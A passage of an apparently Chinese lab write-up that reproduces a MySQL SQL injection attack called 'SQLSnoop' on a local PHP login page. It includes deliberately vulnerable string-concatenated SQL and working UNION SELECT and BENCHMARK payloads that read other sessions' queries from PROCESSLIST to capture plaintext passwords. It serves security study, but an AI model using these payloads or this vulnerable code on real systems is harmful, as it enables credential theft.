class="variable">$message</span> = <span class="string">&#x27;登录验证成功。&#x27;</span>;</span><br><span class="line">                        <span class="variable">$ok</span> = <span class="literal">true</span>;</span><br><span class="line">                    &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">                        <span class="variable">$message</span> = <span class="string">&#x27;用户名或测试密码不正确。&#x27;</span>;</span><br><span class="line">                    &#125;</span><br><span class="line">                &#125;</span><br><span class="line">            &#125; <span class="keyword">catch</span> (PDOException <span class="variable">$e</span>) &#123;</span><br><span class="line">                <span class="comment">// Do not echo or log SQL text, bound parameters, or passwords.</span></span><br><span class="line">                <span class="keyword">if</span> (<span class="variable">$action</span> === <span class="string">&#x27;register&#x27;</span> &amp;&amp; <span class="variable">$e</span>-&gt;<span class="title function_ invoke__">getCode</span>() === <span class="string">&#x27;23000&#x27;</span>) &#123;</span><br><span class="line">                    <span class="variable">$message</span> = <span class="string">&#x27;测试账户已存在。&#x27;</span>;</span><br><span class="line">                &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">                    <span class="title function_ invoke__">http_response_code</span>(<span class="number">503</span>);</span><br><span class="line">                    <span class="variable">$message</span> = <span class="string">&#x27;数据库操作未完成，请检查本地实验数据库配置。&#x27;</span>;</span><br><span class="line">                &#125;</span><br><span class="line">            &#125; <span class="keyword">catch</span> (<span class="built_in">Throwable</span> <span class="variable">$e</span>) &#123;</span><br><span class="line">                <span class="title function_ invoke__">http_response_code</span>(<span class="number">503</span>);</span><br><span class="line">                <span class="variable">$message</span> = <span class="string">&#x27;本地实验配置或业务处理失败。&#x27;</span>;</span><br><span class="line">            &#125;</span><br><span class="line">        &#125;</span><br><span class="line">    &#125; <span class="keyword">else</span> &#123;</span><br><span class="line">        <span class="title function_ invoke__">http_response_code</span>(<span class="number">400</span>);</span><br><span class="line">        <span class="variable">$message</span> = <span class="string">&#x27;无效的操作。&#x27;</span>;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"><span class="variable">$user</span> = <span class="variable">$_SESSION</span>[<span class="string">&#x27;user&#x27;</span>] ?? <span class="literal">null</span>;</span><br><span class="line"><span class="meta">?&gt;</span></span><br><span class="line">&lt;!doctype html&gt;</span><br><span class="line">&lt;html lang=<span class="string">&quot;zh-CN&quot;</span>&gt;</span><br><span class="line">&lt;head&gt;</span><br><span class="line">&lt;meta charset=<span class="string">&quot;UTF-8&quot;</span>&gt;</span><br><span class="line">&lt;meta name=<span class="string">&quot;viewport&quot;</span> content=<span class="string">&quot;width=device-width, initial-scale=1&quot;</span>&gt;</span><br><span class="line">&lt;title&gt;SQLSnoop Level <span class="number">4</span> · Local Lab&lt;/title&gt;</span><br><span class="line">&lt;style&gt;</span><br><span class="line">*&#123;box-sizing:border-box&#125;body&#123;margin:<span class="number">0</span>;background:<span class="comment">#eef2f6;color:#173047;font:15px/1.6 system-ui,sans-serif&#125;</span></span><br><span class="line">main&#123;max-width:<span class="number">520</span>px;margin:<span class="number">8</span>vh auto;background:<span class="comment">#fff;padding:28px;border:1px solid #d9e2ec;border-radius:12px&#125;</span></span><br><span class="line">h1&#123;font-size:<span class="number">23</span>px;line-height:<span class="number">1.3</span>;margin:<span class="number">0</span> <span class="number">0</span> <span class="number">8</span>px&#125;p&#123;margin:<span class="number">8</span>px <span class="number">0</span> <span class="number">20</span>px;color:<span class="comment">#526575&#125;</span></span><br><span class="line">label&#123;display:block;margin-top:<span class="number">14</span>px;font-weight:<span class="number">600</span>&#125;input&#123;display:block;width:<span class="number">100</span>%;padding:<span class="number">10</span>px;border:<span class="number">1</span>px solid <span class="comment">#b7c6d3;border-radius:6px;font:inherit&#125;</span></span><br><span class="line">.buttons&#123;display:flex;gap:<span class="number">10</span>px;margin-top:<span class="number">20</span>px&#125;button&#123;flex:<span class="number">1</span>;border:<span class="number">0</span>;background:<span class="comment">#21546e;color:#fff;border-radius:6px;padding:11px;font:inherit;font-weight:600;cursor:pointer&#125;</span></span><br><span class="line">button.secondary&#123;background:<span class="comment">#e7edf2;color:#173047&#125;.status&#123;padding:10px 12px;border-radius:6px;background:#fce9e6;color:#762e25;margin:12px 0&#125;.success&#123;background:#e9f5ec;color:#22613a&#125;</span></span><br><span class="line">@<span class="title function_ invoke__">media</span>(max-<span class="attr">width</span>:<span class="number">560</span>px)&#123;main&#123;margin:<span class="number">20</span>px <span class="number">12</span>px;padding:<span class="number">20</span>px&#125;&#125;</span><br><span class="line">&lt;/style&gt;</span><br><span class="line">&lt;/head&gt;&lt;body&gt;&lt;main&gt;</span><br><span class="line">&lt;h1&gt;SQLSnoop Level <span class="number">4</span> 本地业务基准&lt;/h1&gt;</span><br><span class="line">&lt;p&gt;仅使用虚构账户。数据通过参数绑定提交，密码在 PHP 中哈希后保存。&lt;/p&gt;</span><br><span class="line"><span class="meta">&lt;?php</span> <span class="keyword">if</span> (<span class="variable">$message</span> !== <span class="string">&#x27;&#x27;</span>): <span class="meta">?&gt;</span></span><br><span class="line">&lt;div role=<span class="string">&quot;status&quot;</span> <span class="class"><span class="keyword">class</span>=&quot;<span class="title">status</span>&lt;?= $<span class="title">ok</span> ? &#x27; <span class="title">success</span>&#x27; : &#x27;&#x27; ?&gt;&quot;&gt;&lt;?= <span class="title">h</span>($<span class="title">message</span>) ?&gt;&lt;/<span class="title">div</span>&gt;</span></span><br><span class="line"><span class="class">&lt;?<span class="title">php</span> <span class="title">endif</span>; ?&gt;</span></span><br><span class="line"><span class="class">&lt;?<span class="title">php</span> <span class="title">if</span> (<span class="title">is_string</span>($<span class="title">user</span>)): ?&gt;</span></span><br><span class="line"><span class="class">&lt;<span class="title">p</span>&gt;当前实验登录身份：&lt;<span class="title">strong</span>&gt;&lt;?= <span class="title">h</span>($<span class="title">user</span>) ?&gt;&lt;/<span class="title">strong</span>&gt;&lt;/<span class="title">p</span>&gt;</span></span><br><span class="line"><span class="class">&lt;<span class="title">form</span> <span class="title">method</span>=&quot;<span class="title">post</span>&quot;&gt;</span></span><br><span class="line"><span class="class">&lt;<span class="title">input</span> <span class="title">type</span>=&quot;<span class="title">hidden</span>&quot; <span class="title">name</span>=&quot;<span class="title">csrf</span>&quot; <span class="title">value</span>=&quot;&lt;?= <span class="title">h</span>($<span class="title">_SESSION</span>[&#x27;<span class="title">csrf</span>&#x27;]) ?&gt;&quot;&gt;</span></span><br><span class="line"><span class="class">&lt;<span class="title">button</span> <span class="title">name</span>=&quot;<span class="title">action</span>&quot; <span class="title">value</span>=&quot;<span class="title">logout</span>&quot; <span class="title">type</span>=&quot;<span class="title">submit</span>&quot;&gt;退出登录&lt;/<span class="title">button</span>&gt;</span></span><br><span class="line"><span class="class">&lt;/<span class="title">form</span>&gt;</span></span><br><span class="line"><span class="class">&lt;?<span class="title">php</span> <span class="title">else</span>: ?&gt;</span></span><br><span class="line"><span class="class">&lt;<span class="title">form</span> <span class="title">method</span>=&quot;<span class="title">post</span>&quot;&gt;</span></span><br><span class="line"><span class="class">&lt;<span class="title">input</span> <span class="title">type</span>=&quot;<span class="title">hidden</span>&quot; <span class="title">name</span>=&quot;<span class="title">csrf</span>&quot; <span class="title">value</span>=&quot;&lt;?= <span class="title">h</span>($<span class="title">_SESSION</span>[&#x27;<span class="title">csrf</span>&#x27;]) ?&gt;&quot;&gt;</span></span><br><span class="line"><span class="class">&lt;<span class="title">label</span> <span class="title">for</span>=&quot;<span class="title">username</span>&quot;&gt;测试用户名&lt;/<span class="title">label</span>&gt;</span></span><br><span class="line"><span class="class">&lt;<span class="title">input</span> <span class="title">id</span>=&quot;<span class="title">username</span>&quot; <span class="title">name</span>=&quot;<span class="title">username</span>&quot; <span class="title">autocomplete</span>=&quot;<span class="title">username</span>&quot; <span class="title">required</span> <span class="title">minlength</span>=&quot;3&quot; <span class="title">maxlength</span>=&quot;32&quot; <span class="title">pattern</span>=&quot;[<span class="title">a</span>-<span class="title">zA</span>-<span class="title">Z0</span>-9<span class="title">_</span>]</span>&#123;<span class="number">3</span>,<span class="number">32</span>&#125;<span class="string">&quot;&gt;</span></span><br><span class="line"><span class="string">&lt;label for=&quot;</span>password<span class="string">&quot;&gt;测试密码&lt;/label&gt;</span></span><br><span class="line"><span class="string">&lt;input id=&quot;</span>password<span class="string">&quot; name=&quot;</span>password<span class="string">&quot; type=&quot;</span>password<span class="string">&quot; autocomplete=&quot;</span>off<span class="string">&quot; required minlength=&quot;</span><span class="number">12</span><span class="string">&quot; maxlength=&quot;</span><span class="number">64</span><span class="string">&quot;&gt;</span></span><br><span class="line"><span class="string">&lt;div class=&quot;</span>buttons<span class="string">&quot;&gt;</span></span><br><span class="line"><span class="string">&lt;button type=&quot;</span>submit<span class="string">&quot; class=&quot;</span>secondary<span class="string">&quot; name=&quot;</span>action<span class="string">&quot; value=&quot;</span>register<span class="string">&quot;&gt;注册&lt;/button&gt;</span></span><br><span class="line"><span class="string">&lt;button type=&quot;</span>submit<span class="string">&quot; name=&quot;</span>action<span class="string">&quot; value=&quot;</span>login<span class="string">&quot;&gt;登录&lt;/button&gt;</span></span><br><span class="line"><span class="string">&lt;/div&gt;</span></span><br><span class="line"><span class="string">&lt;/form&gt;</span></span><br><span class="line"><span class="string">&lt;?php endif; ?&gt;</span></span><br><span class="line"><span class="string">&lt;/main&gt;&lt;/body&gt;&lt;/html&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>记录三个指标的初始值</p>
+<table>
+<thead>
+<tr>
+<th>指标</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Com_stmt_prepare</td>
+<td>预编译语句相关命令次数</td>
+</tr>
+<tr>
+<td>Com_stmt_execute</td>
+<td>预编译语句执行相关命令次数</td>
+</tr>
+<tr>
+<td>Com_stmt_close</td>
+<td>预编译语句关闭相关命令次数</td>
+</tr>
+</tbody></table>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SHOW</span> <span class="keyword">GLOBAL</span> STATUS</span><br><span class="line"><span class="keyword">WHERE</span> Variable_name <span class="keyword">IN</span> (</span><br><span class="line">    <span class="string">&#x27;Com_stmt_prepare&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;Com_stmt_execute&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;Com_stmt_close&#x27;</span></span><br><span class="line">);</span><br></pre></td></tr></table></figure>
+
+<p><img src="https://pic1.imgdb.cn/i/035Joq22kz6lFyGC6547Ej.png" alt="pasted_1798051333945_xytpic.png"></p>
+<p>测试用户注册</p>
+<p><img src="https://pic1.imgdb.cn/i/035JorRuR6OTkQk95YDptV.png" alt="pasted_1798051390099_mqk8ot.png"></p>
+<p>观察预编译语句相关计数是否增加</p>
+<p><img src="https://pic1.imgdb.cn/i/035JosJ42gNmUFws4KH0jo.png" alt="pasted_1798051423633_ucdoam.png"></p>
+<h3 id="Web-用户身份与数据库连接身份映射实验"><a href="#Web-用户身份与数据库连接身份映射实验" class="headerlink" title="Web 用户身份与数据库连接身份映射实验"></a>Web 用户身份与数据库连接身份映射实验</h3><p>真实 Web 应用可能存在大量注册用户，但后端使用的是固定的 MySQL 业务账户。我们需要确认当前系统是否采用这种架构</p>
+<h4 id="实验目标"><a href="#实验目标" class="headerlink" title="实验目标"></a>实验目标</h4><p>创建两个不同的 Web 用户，分别登录系统，观察：</p>
+<ul>
+<li><p>Web 用户名是否不同</p>
+</li>
+<li><p>MySQL 认证账户是否相同</p>
+</li>
+<li><p>数据库连接编号是否不同</p>
+</li>
+</ul>
+<p><img src="https://pic1.imgdb.cn/i/035JovnwXl5Gg9n2Tb3WTK.png" alt="pasted_1798051561356_cr7d5s.png"></p>
+<h4 id="修改-index-php"><a href="#修改-index-php" class="headerlink" title="修改 index.php"></a>修改 <code>index.php</code></h4><p>本次添加一个临时实验诊断功能，只展示当前用户请求对应的数据库身份及连接编号</p>
+<h5 id="初始化诊断变量"><a href="#初始化诊断变量" class="headerlink" title="初始化诊断变量"></a>初始化诊断变量</h5><p>找到 <code>$ok = false;</code>，在其下方添加 <code>$labIdentity = null;</code></p>
+<h5 id="获取当前数据库连接信息"><a href="#获取当前数据库连接信息" class="headerlink" title="获取当前数据库连接信息"></a>获取当前数据库连接信息</h5><p>找到登录成功分支中的 <code>$message = &#39;登录验证成功。&#39;;</code></p>
+<p>在其前面添加</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$labIdentity</span> = <span class="variable">$pdo</span>-&gt;<span class="title function_ invoke__">query</span>(</span><br><span class="line">    <span class="string">&quot;SELECT CURRENT_USER() AS db_account,</span></span><br><span class="line"><span class="string">            CONNECTION_ID() AS connection_id&quot;</span></span><br><span class="line">)-&gt;<span class="title function_ invoke__">fetch</span>();</span><br></pre></td></tr></table></figure>
+
+<h5 id="显示实验结果"><a href="#显示实验结果" class="headerlink" title="显示实验结果"></a>显示实验结果</h5><p>在 HTML 中找到显示当前登录身份的位置，在其下方添加：</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php if ($labIdentity !== null): ?&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">p</span>&gt;</span></span><br><span class="line">        数据库账户：</span><br><span class="line">        &lt;?= h($labIdentity[&#x27;db_account&#x27;]) ?&gt;</span><br><span class="line">    <span class="tag">&lt;/<span class="name">p</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">p</span>&gt;</span></span><br><span class="line">        数据库连接 ID：</span><br><span class="line">        &lt;?= h((string)$labIdentity[&#x27;connection_id&#x27;]) ?&gt;</span><br><span class="line">    <span class="tag">&lt;/<span class="name">p</span>&gt;</span></span><br><span class="line"><span class="meta">&lt;?php endif; ?&gt;</span></span><br></pre></td></tr></table></figure>
+
+<p>这样，成功登录后会显示该次请求实际使用的数据库身份</p>
+<h4 id="分别登录两个-Web-用户"><a href="#分别登录两个-Web-用户" class="headerlink" title="分别登录两个 Web 用户"></a>分别登录两个 Web 用户</h4><p>使用普通浏览器窗口登录 lab_member_001</p>
+<p>再使用浏览器无痕窗口注册并登录 lab_member_002</p>
+<p><img src="https://pic1.imgdb.cn/i/035Jp3bRp3NGpIbgHbIf6M.png" alt="pasted_1798051869534_s6leyf.png"></p>
+<p><img src="https://pic1.imgdb.cn/i/035Jp3FaGH0rQQD9qydse7.png" alt="pasted_1798051855284_j723k8.png"></p>
+<table>
+<thead>
+<tr>
+<th>观察指标</th>
+<th>Web 用户 A</th>
+<th>Web 用户 B</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>数据库认证账户</td>
+<td><a href="mailto:&#x6c;&#x65;&#118;&#x65;&#x6c;&#52;&#x5f;&#x77;&#x65;&#98;&#x5f;&#x6c;&#x6f;&#x63;&#97;&#108;&#x40;&#49;&#x32;&#x37;&#x2e;&#x30;&#46;&#48;&#46;&#x31;">level4_web_local@127.0.0.1</a></td>
+<td><a href="mailto:&#x6c;&#x65;&#118;&#x65;&#108;&#x34;&#x5f;&#x77;&#101;&#98;&#x5f;&#x6c;&#x6f;&#x63;&#x61;&#108;&#x40;&#49;&#50;&#55;&#46;&#48;&#46;&#48;&#46;&#49;">level4_web_local@127.0.0.1</a></td>
+</tr>
+<tr>
+<td>Connection ID</td>
+<td>12</td>
+<td>14</td>
+</tr>
+<tr>
+<td>数据库认证身份</td>
+<td>相同</td>
+<td>相同</td>
+</tr>
+<tr>
+<td>数据库连接</td>
+<td>不同</td>
+<td>不同</td>
+</tr>
+</tbody></table>
+<p>这证明当前应用采用了多个 Web 用户共用一个数据库业务账户的架构</p>
+<p><img src="https://pic1.imgdb.cn/i/035Jp5d0CFdRGvXbeC9S6R.png" alt="pasted_1798051948785_ixye4h.png"></p>
+<h3 id="SQL-注入跨会话截获实验"><a href="#SQL-注入跨会话截获实验" class="headerlink" title="SQL 注入跨会话截获实验"></a>SQL 注入跨会话截获实验</h3><p>前面的 PoC 只验证了”同一会话内明文出现在自身 SQL 的 INFO 中”，账户隔离和 PROCESS 权限实验也只验证了”可见性规则”。本节要完成的是 SQLSnoop 的完整攻击链：攻击者通过 Web 应用的 SQL 注入点，跨会话读取受害者的 SQL 文本，从 PROCESSLIST.INFO 中直接截获明文密码</p>
+<p>本次实验需要弄清楚四个问题：</p>
+<ul>
+<li><p>真实业务场景里，SQLSnoop 的攻击前提如何构造？</p>
+</li>
+<li><p>攻击者如何在不直连数据库的情况下，通过 SQL 注入轮询 PROCESSLIST？</p>
+</li>
+<li><p>明文只在 SQL 执行的瞬态窗口内出现，攻击者如何保证捕获成功率？</p>
+</li>
+<li><p>哪些因素会阻断跨会话截获？</p>
+</li>
+</ul>
+<p>SQLSnoop 的攻击前提是应用将明文密码直接传给 SQL 层哈希函数。改造后的 <code>index.php</code> 注册与登录逻辑如下：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 注册：VULNERABLE BY DESIGN，字符串拼接</span></span><br><span class="line"><span class="variable">$sql</span> = <span class="string">&quot;INSERT INTO level4_users (username, password_hash) &quot;</span></span><br><span class="line">     . <span class="string">&quot;VALUES (&#x27;<span class="subst">$username</span>&#x27;, MD5(&#x27;<span class="subst">$password</span>&#x27;))&quot;</span>;</span><br><span class="line"><span class="variable">$pdo</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="variable">$sql</span>);</span><br><span class="line"></span><br><span class="line"><span class="comment">// 登录：username / password 均直接拼接</span></span><br><span class="line"><span class="variable">$sql</span> = <span class="string">&quot;SELECT id, username, password_hash FROM level4_users &quot;</span></span><br><span class="line">     . <span class="string">&quot;WHERE username = &#x27;<span class="subst">$username</span>&#x27; AND password_hash = MD5(&#x27;<span class="subst">$password</span>&#x27;) LIMIT 1&quot;</span>;</span><br></pre></td></tr></table></figure>
+
+<h4 id="攻击脚本"><a href="#攻击脚本" class="headerlink" title="攻击脚本"></a>攻击脚本</h4><p>攻击者脚本因此需要满足两个约束：</p>
+<table>
+<thead>
+<tr>
+<th>约束</th>
+<th>实现方式</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>注册由脚本完成（模拟受害者侧）</td>
+<td>向 <code>index.php</code> 发 POST，带 CSRF token</td>
+</tr>
+<tr>
+<td>轮询不直连数据库，通过 SQL 注入执行</td>
+<td>向登录接口注入 <code>UNION SELECT</code> 读 PROCESSLIST</td>
+</tr>
+</tbody></table>
+<h4 id="受害者侧设计"><a href="#受害者侧设计" class="headerlink" title="受害者侧设计"></a>受害者侧设计</h4><p>注册 SQL 本身执行只需几毫秒，但 SQL 文本在数据库内部的驻留窗口天然存在，攻击者不需要控制它，只需要在它存在的时候轮询到</p>
+<p>MySQL 从 <code>alloc_query()</code> 分配查询缓冲区并 <code>THD::set_query()</code> 写入 <code>m_query_string</code> 的那一刻起，到 <code>THD::reset_query()</code> 清空为止，SQL 文本在整个解析、优化、执行、清理阶段都驻留于 <code>PROCESSLIST.INFO</code> 字段中</p>
+<p>实测这个窗口约 10ms 量级（远大于纯 SQL 执行时间几毫秒），8 线程高频轮询（平均轮询周期约 2ms）即可在自然条件下实现 94% 的捕获率</p>
+<p>单次注册的 SQL 窗口只有约 10ms，单次结果只能说明“抓到了&#x2F;没抓到”，无法统计概率。脚本连续触发 <code>NUM_REQUESTS = 50</code> 次普通注册，每次用不同的用户名，密码固定为 <code>SuperSecret123!</code></p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">username = f<span class="string">&quot;&#123;BATCH_PREFIX&#125;&#123;idx:03d&#125;&quot;</span>   <span class="comment"># 例：snoop_victim_1798060784_000</span></span><br><span class="line">data = &#123;</span><br><span class="line">    <span class="string">&quot;csrf&quot;</span>: csrf,</span><br><span class="line">    <span class="string">&quot;action&quot;</span>: <span class="string">&quot;register&quot;</span>,</span><br><span class="line">    <span class="string">&quot;username&quot;</span>: username,</span><br><span class="line">    <span class="string">&quot;password&quot;</span>: VICTIM_PASSWORD,</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<h4 id="攻击者轮询侧设计"><a href="#攻击者轮询侧设计" class="headerlink" title="攻击者轮询侧设计"></a>攻击者轮询侧设计</h4><figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">POLL_PAYLOAD = (</span><br><span class="line">    <span class="string">&quot;&#x27; UNION SELECT 1, INFO COLLATE utf8_general_ci, &#x27;x&#x27; COLLATE utf8_general_ci &quot;</span></span><br><span class="line">    <span class="string">&quot;FROM information_schema.PROCESSLIST &quot;</span></span><br><span class="line">    <span class="string">&quot;WHERE ID != CONNECTION_ID() &quot;</span></span><br><span class="line">    <span class="string">&quot;AND INFO LIKE &#x27;INSERT INTO level4_users%&#x27; &quot;</span></span><br><span class="line">    <span class="string">&quot;AND INFO LIKE &#x27;%MD5(%&#x27; &quot;</span></span><br><span class="line">    <span class="string">&quot;LIMIT 1 -- &quot;</span></span><br><span class="line">)</span><br></pre></td></tr></table></figure>
+
+<ol>
+<li><p><code>&#39; UNION SELECT 1, INFO ..., &#39;x&#39; ...</code>：先用 <code>&#39;</code> 闭合原字符串，再拼一个 <code>UNION SELECT；3</code> 个字段是为了和原查询的列数对齐，<code>INFO</code> 就是要偷的“别人正在跑的 SQL”</p>
+</li>
+<li><p><code>COLLATE utf8_general_ci</code>：<code>PROCESSLIST.INFO</code> 是 utf8mb4 文本，和原查询排序规则不一致会报 “Illegal mix of collations”，强制统一编码以便 UNION 成功</p>
+</li>
+<li><p><code>FROM information_schema.PROCESSLIST</code>：MySQL 的“连接监视器”：记录所有连接当前正在执行的语句（INFO 列）</p>
+</li>
+<li><p><code>WHERE ID != CONNECTION_ID()</code>：排除自己这条连接，只看别人的查询（没有 PROCESS 权限时本来也只能看到自己）</p>
+</li>
+<li><p><code>INFO LIKE &#39;INSERT INTO level4_users%&#39;</code>：只盯 level4_users 表的插入语句（别人注册&#x2F;改密码时触发）</p>
+</li>
+<li><p><code>AND INFO LIKE &#39;%MD5(%&#39;</code>：进一步筛出带 <code>MD5(...)</code> 的语句——明文密码就写在括号里</p>
+</li>
+<li><p><code>LIMIT 1 --</code>：取一条，<code>--</code> 注释掉原查询剩余部分</p>
+</li>
+</ol>
+<p><code>index.php</code> 登录成功分支会 <code>session_regenerate_id()</code> 并重置 <code>$_SESSION[&#39;csrf&#39;]</code></p>
+<p>轮询线程每次 <code>UNION</code> 命中都会走登录成功分支，CSRF 立即失效。脚本在捕获后把本地 <code>csrf = None</code>，下一轮先 GET 拿新 token。这也是轮询周期不是严格 2ms、而平均约 2ms 的原因之一</p>
+<h4 id="统计侧设计"><a href="#统计侧设计" class="headerlink" title="统计侧设计"></a>统计侧设计</h4><p>同一条受害者 SQL 在 10ms 窗口内会被多个线程反复读到，<code>captures</code> 总数 758 条里大部分是同一 SQL 的重复命中。真正有意义的是“50 次请求里有多少次被捕获过”，所以从 INFO 里用正则提取用户名，去重后计数</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">def <span class="title function_ invoke__">extract_username</span>(info):</span><br><span class="line">    m = re.<span class="title function_ invoke__">search</span>(r<span class="string">&quot;VALUES \(&#x27;([^&#x27;]+)&#x27;&quot;</span>, info)</span><br><span class="line">    <span class="keyword">return</span> m.<span class="title function_ invoke__">group</span>(<span class="number">1</span>) <span class="keyword">if</span> m <span class="keyword">else</span> None</span><br></pre></td></tr></table></figure>
+
+<p><img src="https://pic1.imgdb.cn/i/035Jst6vh94jDMnKjtDLcR.png" alt="pasted_1798061234429_jabfac.png"></p>
+<p>当然，命中率并不总是这么高</p>
+<p><img src="https://pic1.imgdb.cn/i/035JsubCPnKjkHIfcxmkif.png" alt="pasted_1798061293747_rj5ooy.png"></p>
+<h3 id="单条注入-SQL-内轮询循环实验"><a href="#单条注入-SQL-内轮询循环实验" class="headerlink" title="单条注入 SQL 内轮询循环实验"></a>单条注入 SQL 内轮询循环实验</h3><p>即使受害者 SQL 只有毫秒级窗口，攻击者用 8 线程高频 HTTP 轮询也能达到 94% 捕获率。但那条路径依赖两个条件：PHP 多 worker 并发、攻击者持续发请求。论文的核心技术不是这样——它将整个轮询循环封装在一条注入 SQL 内部，攻击者只发一次请求，数据库自己完成高频轮询，结果一次带回</p>
+<p>本次实验要弄清楚四个问题：</p>
+<ul>
+<li><p>如何在 MySQL 5.7 的单条 SQL 内实现”循环轮询”？</p>
+</li>
+<li><p><code>BENCHMARK()</code> 与用户变量如何配合累积捕获结果？</p>
+</li>
+<li><p>单语句循环的轮询频率与 HTTP 轮询相比有何差异？</p>
+</li>
+<li><p>这条路径在实际注入中面临哪些约束？</p>
+</li>
+</ul>
+<h4 id="为什么需要单语句循环"><a href="#为什么需要单语句循环" class="headerlink" title="为什么需要单语句循环"></a>为什么需要单语句循环</h4><table>
+<thead>
+<tr>
+<th>维度</th>
+<th>L6（多线程 HTTP 轮询）</th>
+<th>单语句循环</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>攻击者 HTTP 请求数</td>
+<td>1621 次 POST</td>
+<td>1 次 POST</td>
+</tr>
+<tr>
+<td>依赖 PHP 并发</td>
+<td>是（多 worker）</td>
+<td>否</td>
+</tr>
+<tr>
+<td>轮询频率瓶颈</td>
+<td>HTTP RTT ~2ms</td>
+<td>数据库内部，微秒级</td>
+</tr>
+<tr>
+<td>CSRF 刷新盲区</td>
+<td>存在（94% 中的 3 次漏网）</td>
+<td>循环内连续覆盖，无盲区</td>
+</tr>
+<tr>
+<td>结果回传</td>
+<td>每次响应的 <strong></td>
+<td>单次响应携带累积 @snoop</td>
+</tr>
+</tbody></table>
+<h4 id="Payload"><a href="#Payload" class="headerlink" title="Payload"></a>Payload</h4><p>一条 SQL 里用 <code>BENCHMARK</code> 循环 500 万次，反复读 PROCESSLIST 抓别人正在跑的注册语句，把带明文密码的 SQL 累积进 <code>@snoop</code>，最后借 UNION 回显出来</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">POLL_PAYLOAD = (</span><br><span class="line">    <span class="string">&quot;&#x27; UNION SELECT 1, CAST(@snoop AS CHAR(5000)) COLLATE utf8_general_ci, &#x27;x&#x27; &quot;</span></span><br><span class="line">    <span class="string">&quot;FROM (SELECT 1) AS t &quot;</span></span><br><span class="line">    <span class="string">&quot;WHERE BENCHMARK(5000000, @snoop := LEFT(CONCAT_WS(0x0a, &quot;</span></span><br><span class="line">    <span class="string">&quot;NULLIF(@snoop, &#x27;&#x27;), &quot;</span></span><br><span class="line">    <span class="string">&quot;NULLIF(COALESCE((&quot;</span></span><br><span class="line">    <span class="string">&quot;SELECT MAX(INFO) FROM information_schema.PROCESSLIST &quot;</span></span><br><span class="line">    <span class="string">&quot;WHERE ID != CONNECTION_ID() &quot;</span></span><br><span class="line">    <span class="string">&quot;AND INFO LIKE &#x27;INSERT INTO level4_users%&#x27; &quot;</span></span><br><span class="line">    <span class="string">&quot;AND INFO LIKE &#x27;%MD5(%&#x27;), &#x27;&#x27;), &#x27;&#x27;)&quot;</span></span><br><span class="line">    <span class="string">&quot;), 5000)) = 0 -- &quot;</span></span><br><span class="line">)</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th>片段</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>&#39; UNION SELECT 1, CAST(@snoop AS CHAR(5000)) ..., &#39;x&#39; &#39;</code></td>
+<td>闭合原字符串并拼 3 列 <code>UNION</code>，与 <code>id, username, password_hash</code> 对齐；<code>@snoop</code> 放第 2 列，登录成功后回显在 <code>&lt;strong&gt;</code> 里</td>
+</tr>
+<tr>
+<td><code>CAST(@snoop AS CHAR(5000))</code></td>
+<td>把变量固定成 5000 字节字符串，避免继承 <code>username</code> 的 <code>VARCHAR(32)</code> 被截断</td>
+</tr>
+<tr>
+<td><code>COLLATE utf8_general_ci</code></td>
+<td>统一排序规则，否则 <code>UNION</code> 报 <code>Illegal mix of collations</code></td>
+</tr>
+<tr>
+<td><code>FROM (SELECT 1) AS t</code></td>
+<td>恒一行派生表，让 <code>WHERE</code> 能挂 <code>BENCHMARK</code>，且保证 <code>UNION</code> 返回一行</td>
+</tr>
+<tr>
+<td><code>WHERE BENCHMARK(5000000, @snoop := ...) = 0</code></td>
+<td>单条 SQL 内循环 500 万次（约 3 秒）；<code>WHERE</code> 先于 <code>SELECT</code>，返回的是循环后的 <code>@snoop</code></td>
+</tr>
